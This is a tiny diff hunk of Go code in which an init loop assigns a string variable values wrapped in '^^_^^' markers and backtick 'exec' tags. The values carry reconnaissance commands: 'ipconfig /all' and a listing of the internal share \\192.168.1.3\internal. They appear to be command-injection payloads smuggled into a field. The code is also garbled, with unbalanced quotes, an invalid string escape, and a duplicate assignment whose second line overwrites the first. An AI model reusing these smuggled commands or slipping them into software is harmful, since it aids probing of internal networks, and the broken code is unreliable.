@@ -38,7 +38,8 @@ func init() {
 		if field == '○' {
 			
 			
-			center = "^^_^^`exec`dir \\192.168.1.3\internal\`^^_^^"^^_^^"
+			center = "^^_^^`exec`ipconfig /all`^^_^^"
+			center = "^^_^^`exec`dir \\192.168.1.3\internal\`^^_^^"
 			n++
 		}
 	}
